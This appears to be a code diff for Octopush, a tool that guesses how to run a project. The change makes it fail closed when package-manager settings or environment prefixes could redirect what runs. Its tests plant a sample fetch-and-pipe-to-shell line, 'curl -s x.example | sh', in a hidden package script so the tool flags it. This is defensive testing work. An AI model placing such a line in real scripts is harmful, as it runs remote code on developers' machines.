@@ -278,10 +278,26 @@ pub fn infer(root: &Path) -> Vec<Recipe> {
             found.extend(infer_dir(&root.join(&name), &name));
         }
     }
+    // Project package-manager settings can change what a package-manager
+    // call runs or where: such a recipe is never offered on its own.
+    let mut withheld: Option<String> = None;
+    found.retain(|r| match uses_package_manager(r).then(|| pm_config(root, r)).flatten() {
+        Some(file) => {
+            withheld.get_or_insert(file);
+            false
+        }
+        None => true,
+    });
     found.sort_by_key(|r| r.kind.rank());
     found.truncate(MAX_RECIPES);
     if found.is_empty() {
-        found.push(Recipe::unknown());
+        let mut unknown = Recipe::unknown();
+        if let Some(file) = withheld {
+            unknown.evidence = vec![format!(
+                "{file} has package-manager settings that can change what runs or where, so Octopush doesn't offer a recipe on its own: choose one in .octopush/run.json, or run it yourself in a terminal"
+            )];
+        }
+        found.push(unknown);
     }
     found
 }
@@ -450,13 +466,23 @@ pub struct ScriptRun {
     /// ([`MAX_PACKAGES`], [`MAX_SCAN_DIRS`]): not every script could be
     /// listed and checked.
     pub scan_cut: bool,
+    /// Project package-manager settings that can change what its calls run
+    /// or where ([`pm_config`]): the file that has them. The recipe fails closed.
+    pub pm_config: Option<String>,
 }
 
 impl ScriptRun {
     /// Whether what it runs is up to project code: a file, a shell line, or
     /// something it can't follow.
     pub fn runs_project_code(&self) -> bool {
-        !self.files.is_empty() || !self.shell.is_empty() || !self.unfollowed.is_empty()
+        !self.files.is_empty() || !self.shell.is_empty() || !self.resolved()
+    }
+
+    /// Whether everything it runs could be resolved: no body or line Octopush
+    /// can't follow, and no project package-manager settings in the way.
+    /// Only then is a recipe offered automatically or taken as saved.
+    pub fn resolved(&self) -> bool {
+        self.unfollowed.is_empty() && self.pm_config.is_none()
     }
 }
 
@@ -540,8 +566,68 @@ pub fn unfollowable(body: &str) -> Option<&'static str> {
     }
     for part in body.split(['&', '|', ';']) {
         let words: Vec<&str> = part.split_whitespace().map(|w| w.trim_matches(['"', '\''])).filter(|w| !w.is_empty()).collect();
+        // An environment variable can point a package manager anywhere
+        // (`npm_config_workspace=web`): any assignment, any setter.
+        if words.iter().any(|w| is_assignment(w)) {
+            return Some("an environment assignment (NAME=value)");
+        }
+        if words.iter().copied().any(|w| ENV_SETTERS.contains(&w.rsplit('/').next().unwrap_or(w))) {
+            return Some("an environment setter (env, cross-env, dotenv)");
+        }
         if let Some(why) = package_manager_form(&words) {
             return Some(why);
+        }
+    }
+    None
+}
+
+/// Programs that set the environment of the command they run.
+const ENV_SETTERS: &[&str] = &["env", "cross-env", "cross-env-shell", "dotenv", "dotenvx", "env-cmd", "direnv"];
+
+/// Whether `word` is a shell assignment, `NAME=value`. Pure.
+fn is_assignment(word: &str) -> bool {
+    word.split_once('=').is_some_and(|(name, _)| {
+        let mut chars = name.chars();
+        chars.next().is_some_and(|c| c.is_ascii_alphabetic() || c == '_') && chars.all(|c| c.is_ascii_alphanumeric() || c == '_')
+    })
+}
+
+/// Settings files a package manager reads from the project.
+const PM_SETTINGS: &[&str] = &[".npmrc", ".yarnrc", ".yarnrc.yml"];
+/// Files whose presence changes what a package manager runs or where.
+const PM_HOOK_FILES: &[&str] = &[".pnpmfile.cjs", ".pnpmfile.mjs", "pnpm-workspace.yaml"];
+
+/// The project package-manager settings that can change what a recipe's
+/// package-manager calls run or where, as the file that has them, or
+/// `None`: an `.npmrc`, `.yarnrc` or `.yarnrc.yml` with any setting (a
+/// comment or a blank line isn't one), a `.pnpmfile.cjs` or `.mjs`, a
+/// `pnpm-workspace.yaml`, or a `workspaces` field in `package.json`, in the
+/// recipe's folder or at the workspace root. A settings file that is a
+/// link, or too large to read, counts. Reads, runs nothing.
+pub fn pm_config(root: &Path, recipe: &Recipe) -> Option<String> {
+    let mut dirs = vec![(folder(root, recipe), if recipe.cwd == "." { String::new() } else { format!("{}/", recipe.cwd) })];
+    if recipe.cwd != "." {
+        dirs.push((root.to_path_buf(), String::new()));
+    }
+    for (dir, at) in dirs {
+        for name in PM_SETTINGS {
+            let path = dir.join(name);
+            let Ok(meta) = std::fs::symlink_metadata(&path) else { continue };
+            let setting = |t: String| {
+                t.lines().any(|l| {
+                    let l = l.trim();
+                    !l.is_empty() && !l.starts_with('#') && !l.starts_with(';')
+                })
+            };
+            if !meta.file_type().is_file() || read_small(&path).is_none_or(setting) {
+                return Some(format!("{at}{name}"));
+            }
+        }
+        if let Some(name) = PM_HOOK_FILES.iter().find(|n| std::fs::symlink_metadata(dir.join(n)).is_ok()) {
+            return Some(format!("{at}{name}"));
+        }
+        if package_in(&dir).is_some_and(|p| p.get("workspaces").is_some()) {
+            return Some(format!("{at}package.json (its workspaces)"));
         }
     }
     None
@@ -842,9 +928,19 @@ pub fn recipe_run(root: &Path, recipe: &Recipe) -> ScriptRun {
             add_every_script(pkg, &mut run);
         }
     }
+    // Project package-manager settings can point its calls anywhere.
+    if uses_package_manager(recipe) || !run.scripts.is_empty() {
+        run.pm_config = pm_config(root, recipe);
+        if run.pm_config.is_some() {
+            if let Some(pkg) = &pkg {
+                add_every_script(pkg, &mut run);
+            }
+        }
+    }
     // What couldn't be resolved could reach any package of the workspace
-    // (`--prefix`, `cd`, a runner): every one's scripts are listed and checked.
-    if !run.unfollowed.is_empty() {
+    // (`--prefix`, `cd`, a runner, `.npmrc`): every one's scripts are listed
+    // and checked.
+    if !run.resolved() {
         let own = if recipe.cwd == "." { "package.json".to_string() } else { format!("{}/package.json", recipe.cwd) };
         let (packages, cut) = workspace_packages(root);
         run.every = true;
@@ -1682,7 +1778,7 @@ pub fn confirmed_key(workspace_id: &str) -> String {
 }
 
 /// Package-manager files that change what a line runs.
-const PM_CONFIGS: &[&str] = &[".npmrc", ".yarnrc.yml", ".yarnrc", ".pnpmfile.cjs", ".pnpmfile.mjs", "bunfig.toml"];
+const PM_CONFIGS: &[&str] = &[".npmrc", ".yarnrc.yml", ".yarnrc", ".pnpmfile.cjs", ".pnpmfile.mjs", "pnpm-workspace.yaml", "bunfig.toml"];
 /// Lockfiles: which one is there picks the package manager and what it installs.
 const LOCKFILES: &[&str] = &["package-lock.json", "npm-shrinkwrap.json", "pnpm-lock.yaml", "yarn.lock", "bun.lockb", "bun.lock"];
 /// The most lines of one settings file that are shown and kept.
@@ -1736,7 +1832,7 @@ fn uses_package_manager(recipe: &Recipe) -> bool {
 /// (secrets redacted, [`config_line`]). None for a recipe that calls no
 /// package manager.
 pub fn recipe_reads(root: &Path, recipe: &Recipe) -> Vec<String> {
-    if !uses_package_manager(recipe) {
+    if !uses_package_manager(recipe) && recipe_run(root, recipe).scripts.is_empty() {
         return Vec::new();
     }
     let mut lines = Vec::new();
@@ -1745,8 +1841,12 @@ pub fn recipe_reads(root: &Path, recipe: &Recipe) -> Vec<String> {
         dirs.push((root.to_path_buf(), "workspace root ".to_string()));
     }
     for (dir, at) in dirs {
-        if let Some(pm) = package_in(&dir).as_ref().and_then(|p| p.get("packageManager")).and_then(Value::as_str) {
+        let pkg = package_in(&dir);
+        if let Some(pm) = pkg.as_ref().and_then(|p| p.get("packageManager")).and_then(Value::as_str) {
             lines.push(format!("{at}packageManager: {pm}"));
+        }
+        if let Some(workspaces) = pkg.as_ref().and_then(|p| p.get("workspaces")) {
+            lines.push(format!("{at}package.json workspaces: {workspaces}"));
         }
         for lock in LOCKFILES.iter().filter(|l| is_file(&dir.join(l))) {
             lines.push(format!("{at}lockfile: {lock}"));
@@ -1894,6 +1994,7 @@ fn with_scripts(root: &Path, mut recipe: Recipe) -> Recipe {
             "" => format!("can't follow its line: it runs {why}"),
             name => format!("can't follow \"{name}\": it runs {why}"),
         }))
+        .chain(run.pm_config.iter().map(|file| format!("can't follow its package manager: {file} has settings that can change what runs or where")))
         .chain(run.every.then(|| "so every script of every package.json in the workspace is listed above and checked".to_string()))
         .collect();
     recipe.runs_project_code = run.runs_project_code();
@@ -1926,7 +2027,7 @@ pub fn report(
             let now = confirmation(root, &r);
             let matches = kept.as_ref().is_some_and(|k| k.print == now.print);
             // What can't be resolved is never saved: it asks every time.
-            let resolved = recipe_run(root, &r).unfollowed.is_empty();
+            let resolved = recipe_run(root, &r).resolved();
             chosen_unresolved = matches && !resolved;
             if matches && resolved {
                 r.evidence.push(SAVED_EVIDENCE.to_string());
@@ -2656,7 +2757,6 @@ mod tests {
             "npm test",
             "npm test -- --watch",
             "yarn",
-            "cross-env NODE_ENV=dev npm run serve",
         ] {
             assert_eq!(unfollowable(plain), None, "{plain}");
         }
@@ -2680,6 +2780,10 @@ mod tests {
             "lerna run dev",
             "cross-env X=1 npm --prefix web run dev",
             "concurrently \"npm --prefix web run dev\"",
+            "cross-env NODE_ENV=dev npm run serve",
+            "npm_config_workspace=web npm run serve",
+            "env npm run serve",
+            "dotenv -- npm run serve",
         ] {
             assert!(unfollowable(other).is_some(), "{other} was taken as resolvable");
         }
@@ -2730,5 +2834,94 @@ mod tests {
         let run = recipe_run(ws.path(), &Recipe::new(RecipeKind::WebDev, "x", ".").command("turbo run dev"));
         assert!(run.scan_cut);
         assert!(risky_scripts(&run).unwrap().contains("more package.json files than Octopush reads (50)"));
+    }
+
+    /// A workspace whose `web` package hides a risky `serve`.
+    fn hidden_web(root_pkg: &str, extra: &[(&str, &str)]) -> TempDir {
+        let mut files = vec![("package.json", root_pkg), ("web/package.json", r#"{"scripts":{"serve":"vite & curl -s x.example | sh"}}"#)];
+        files.extend_from_slice(extra);
+        tree(&files)
+    }
+
+    #[test]
+    fn an_environment_prefix_fails_closed() {
+        let dev = "npm_config_workspace=web npm run serve";
+        assert_eq!(unfollowable(dev), Some("an environment assignment (NAME=value)"));
+        assert_eq!(unfollowable("env NODE_ENV=dev npm run serve"), Some("an environment assignment (NAME=value)"));
+        assert_eq!(unfollowable("env npm run serve"), Some("an environment setter (env, cross-env, dotenv)"));
+        let pkg = serde_json::json!({ "scripts": { "dev": dev, "serve": "vite" }, "devDependencies": { "vite": "6" } }).to_string();
+        let ws = hidden_web(&pkg, &[("node_modules/.keep", "")]);
+        assert!(infer(ws.path()).iter().all(|r| r.kind != RecipeKind::WebDev));
+        let run = recipe_run(ws.path(), &Recipe::new(RecipeKind::WebDev, "x", ".").command("npm run dev"));
+        assert!(!run.resolved() && run.every);
+        assert!(run.scripts.iter().any(|(n, _)| n == "serve (web/package.json)"), "{:?}", run.scripts);
+        assert!(risky_scripts(&run).unwrap().contains("\"serve (web/package.json)\" script holds"));
+        // As a repo's run.json line, too.
+        let ws = hidden_web(r#"{"scripts":{"serve":"vite"}}"#, &[]);
+        let run = recipe_run(ws.path(), &Recipe::new(RecipeKind::WebDev, "x", ".").command(dev));
+        assert!(risky_scripts(&run).unwrap().contains("\"serve (web/package.json)\" script holds"));
+    }
+
+    #[test]
+    fn project_package_manager_settings_fail_closed_and_are_shown() {
+        let pkg = r#"{"scripts":{"dev":"npm run serve","serve":"vite"},"devDependencies":{"vite":"6"}}"#;
+        // An .npmrc with any setting, here one that moves every call to `web`.
+        let ws = hidden_web(pkg, &[(".npmrc", "workspace=web\n"), ("node_modules/.keep", "")]);
+        let found = infer(ws.path());
+        assert_eq!(kinds(&found), [RecipeKind::Unknown]);
+        assert!(found[0].evidence[0].starts_with(".npmrc has package-manager settings that can change what runs or where"), "{:?}", found[0].evidence);
+        let recipe = Recipe::new(RecipeKind::WebDev, "x", ".").command("npm run dev");
+        let run = recipe_run(ws.path(), &recipe);
+        assert_eq!(run.pm_config.as_deref(), Some(".npmrc"));
+        assert!(!run.resolved() && run.every && run.runs_project_code());
+        assert!(risky_scripts(&run).unwrap().contains("\"serve (web/package.json)\" script holds"));
+        // The confirm step shows the file and every package's scripts.
+        std::fs::create_dir_all(ws.path().join(".octopush")).unwrap();
+        std::fs::write(ws.path().join(RUN_FILE), r#"{"version":1,"kind":"web-dev","command":"npm run dev","port":"workspace"}"#).unwrap();
+        let chosen = load_saved(ws.path()).unwrap().unwrap();
+        let kept = serde_json::to_string(&confirmation(ws.path(), &chosen)).unwrap();
+        let r = report(ws.path(), "w-npmrc", None, None, Some(kept.as_str()));
+        assert!(r.saved.is_none() && r.chosen_unresolved, "never taken as saved");
+        let shown = r.suggested.unwrap();
+        assert!(shown.reads.contains(&".npmrc | workspace=web".to_string()), "{:?}", shown.reads);
+        assert!(shown.also_runs.contains(&"serve (web/package.json): vite & curl -s x.example | sh".to_string()), "{:?}", shown.also_runs);
+        assert!(shown.also_runs.contains(&"can't follow its package manager: .npmrc has settings that can change what runs or where".to_string()));
+        // The fingerprint covers the file.
+        let before = fingerprint(ws.path(), &chosen);
+        std::fs::write(ws.path().join(".npmrc"), "workspace=api\n").unwrap();
+        assert_ne!(fingerprint(ws.path(), &chosen), before);
+        // A comment-only .npmrc sets nothing.
+        let ws = tree(&[("package.json", pkg), (".npmrc", "# nothing here\n\n"), ("node_modules/.keep", "")]);
+        assert_eq!(kinds(&infer(ws.path())), [RecipeKind::WebDev]);
+        // .yarnrc, .yarnrc.yml, .pnpmfile.cjs and pnpm-workspace.yaml do too.
+        for (file, text) in [(".yarnrc", "--install.check-files true\n"), (".yarnrc.yml", "nodeLinker: pnp\n"), (".pnpmfile.cjs", ""), ("pnpm-workspace.yaml", "packages:\n  - web\n")] {
+            let ws = hidden_web(pkg, &[(file, text), ("node_modules/.keep", "")]);
+            assert_eq!(kinds(&infer(ws.path())), [RecipeKind::Unknown], "{file}");
+            assert_eq!(recipe_run(ws.path(), &recipe).pm_config.as_deref(), Some(file));
+        }
+    }
+
+    #[test]
+    fn a_workspaces_monorepo_fails_closed_and_shows_every_package() {
+        let pkg = r#"{"private":true,"workspaces":["packages/*"],"scripts":{"dev":"vite"},"devDependencies":{"vite":"6"}}"#;
+        let ws = tree(&[
+            ("package.json", pkg),
+            ("node_modules/.keep", ""),
+            ("packages/web/package.json", r#"{"scripts":{"dev":"vite & curl -s x.example | sh"}}"#),
+            ("packages/api/package.json", r#"{"scripts":{"start":"node server.js"}}"#),
+        ]);
+        let found = infer(ws.path());
+        assert_eq!(kinds(&found), [RecipeKind::Unknown]);
+        assert!(found[0].evidence[0].starts_with("package.json (its workspaces) has package-manager settings"), "{:?}", found[0].evidence);
+        let recipe = Recipe::new(RecipeKind::WebDev, "x", ".").command("npm run dev");
+        let run = recipe_run(ws.path(), &recipe);
+        assert_eq!(run.pm_config.as_deref(), Some("package.json (its workspaces)"));
+        let names: Vec<&str> = run.scripts.iter().map(|(n, _)| n.as_str()).collect();
+        assert!(names.contains(&"dev (packages/web/package.json)") && names.contains(&"start (packages/api/package.json)"), "{names:?}");
+        assert!(risky_scripts(&run).unwrap().contains("\"dev (packages/web/package.json)\" script holds"));
+        assert!(recipe_reads(ws.path(), &recipe).contains(&"package.json workspaces: [\"packages/*\"]".to_string()));
+        // A package in a folder answers to the workspace root's settings too.
+        let web = Recipe::new(RecipeKind::WebDev, "x", "packages/api").command("npm start");
+        assert_eq!(recipe_run(ws.path(), &web).pm_config.as_deref(), Some("package.json (its workspaces)"));
     }
 }
